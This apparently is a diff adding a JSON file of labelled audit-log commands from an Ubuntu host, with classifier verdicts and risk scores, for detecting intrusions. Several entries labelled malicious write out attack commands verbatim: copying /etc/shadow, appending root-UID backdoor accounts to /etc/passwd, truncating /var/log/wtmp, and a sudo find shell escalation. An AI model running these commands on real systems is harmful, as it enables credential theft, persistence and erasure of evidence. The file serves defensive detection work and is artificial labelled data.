@@ -1,0 +1,326 @@
+[
+  {
+    "label": "malicious",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ sudo\\ -n\\ cat\\ /etc/shadow\\ \\>\\ /tmp/.harvest_6876\\;\\ wc\\ -l\\ \\<\\ /tmp/.harvest_6876",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c echo CVAF_SES=$(cat /proc/self/sessionid) CVAF_LOGINUID=$(cat /proc/self/loginuid); sudo -n su - j.carter -c 'cd /tmp && sudo find . -maxdepth 0 -exec /bin/sh -c id \\; -quit'",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ sudo\\ -n\\ cat\\ /etc/shadow\\ \\>\\ /tmp/.harvest_1326\\;\\ wc\\ -l\\ \\<\\ /tmp/.harvest_1326",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ echo\\ \\'svc_backup555:x:0:0:backup\\ service:/tmp:/bin/bash\\'\\ \\|\\ sudo\\ -n\\ tee\\ -a\\ /etc/passwd\\ \\>/dev/null\\;\\ getent\\ passwd\\ svc_backup555",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c echo CVAF_SES=$(cat /proc/self/sessionid) CVAF_LOGINUID=$(cat /proc/self/loginuid); sudo -n su - j.carter -c 'cd /tmp && sudo find . -maxdepth 0 -exec /bin/sh -c id \\; -quit'",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "opposed_support"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "benign",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ whoami\\;\\ sleep\\ 1\\;\\ ss\\ -tulpn\\;\\ sleep\\ 1\\;\\ uname\\ -a\\;\\ sleep\\ 1\\;\\ id\\;\\ sleep\\ 1\\;\\",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "opposed_support"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "benign",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ ss\\ -tulpn\\;\\ sleep\\ 1\\;\\ id\\;\\ sleep\\ 1\\;\\ whoami\\;\\ sleep\\ 1\\;\\",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ echo\\ \\'svc_backup313:x:0:0:backup\\ service:/tmp:/bin/bash\\'\\ \\|\\ sudo\\ -n\\ tee\\ -a\\ /etc/passwd\\ \\>/dev/null\\;\\ getent\\ passwd\\ svc_backup313",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ sudo\\ -n\\ truncate\\ -s\\ 0\\ /var/log/wtmp\\;\\ sudo\\ -n\\ stat\\ -c\\ %s\\ /var/log/wtmp",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "benign",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ du\\ -sh\\ ~\\;\\ sleep\\ \\$\\(\\(RANDOM\\ %\\ 3\\ +\\ 1\\)\\)\\;\\",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "opposed_support"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "benign",
+    "command": "bash -c echo CVAF_SES=$(cat /proc/self/sessionid) CVAF_LOGINUID=$(cat /proc/self/loginuid); du -sh ~; sleep $((RANDOM % 3 + 1));",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "cat /proc/self/loginuid",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.5,
+    "proposed_verdict": "benign",
+    "command": "du -sh /home/bob",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.5,
+    "proposed_verdict": "benign",
+    "command": "sleep 1",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ sudo\\ -n\\ truncate\\ -s\\ 0\\ /var/log/wtmp\\;\\ sudo\\ -n\\ stat\\ -c\\ %s\\ /var/log/wtmp",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ echo\\ \\'svc_backup187:x:0:0:backup\\ service:/tmp:/bin/bash\\'\\ \\|\\ sudo\\ -n\\ tee\\ -a\\ /etc/passwd\\ \\>/dev/null\\;\\ getent\\ passwd\\ svc_backup187",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ sudo\\ -n\\ truncate\\ -s\\ 0\\ /var/log/wtmp\\;\\ sudo\\ -n\\ stat\\ -c\\ %s\\ /var/log/wtmp",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.5,
+    "proposed_verdict": "benign",
+    "command": "tree /etc -L 1",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "/usr/bin/dpkg --status-fd 41 --no-triggers --force-depends --abort-after=1 --remove tree:amd64",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "perl -e @pwd = getpwnam(\"man\"); $) = $( = $pwd[3]; $> = $< = $pwd[2]; exec \"/usr/bin/mandb\", @ARGV -- -pq",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "/usr/bin/dpkg --print-foreign-architectures",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "/usr/bin/python3 /usr/lib/update-notifier/apt-check --human-readable",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "benign",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ whoami\\;\\ sleep\\ 1\\;\\ ss\\ -tulpn\\;\\ sleep\\ 1\\;\\ id\\;\\ sleep\\ 1\\;\\",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "cat /proc/self/loginuid",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "sudo systemctl status ssh --no-pager",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "sudo systemctl status ssh --no-pager",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "sudo -l",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "benign",
+    "verdict": "benign",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.35,
+    "proposed_verdict": "benign",
+    "command": "sudo -l",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "malicious",
+    "stop_reason": "validated",
+    "validation_issues": [],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c echo CVAF_SES=$(cat /proc/self/sessionid) CVAF_LOGINUID=$(cat /proc/self/loginuid); sudo -n su - j.carter -c 'cd /tmp && sudo find . -maxdepth 0 -exec /bin/sh -c id \\; -quit'",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  },
+  {
+    "label": "malicious",
+    "verdict": "investigate",
+    "stop_reason": "review",
+    "validation_issues": [
+      "missing_tool_evidence"
+    ],
+    "risk_score": 0.6,
+    "proposed_verdict": "malicious",
+    "command": "bash -c bash -c echo\\ CVAF_SES=\\$\\(cat\\ /proc/self/sessionid\\)\\ CVAF_LOGINUID=\\$\\(cat\\ /proc/self/loginuid\\)\\;\\ sudo\\ -n\\ cat\\ /etc/shadow\\ \\>\\ /tmp/.harvest_2951\\;\\ wc\\ -l\\ \\<\\ /tmp/.harvest_2951",
+    "source_file": "/home/omartanah/Downloads/cvaf-ds-v2/CVAF-DS-v2/data/ubuntu/20261017T123430Z_day1/raw_audit/audit.log"
+  }
+]
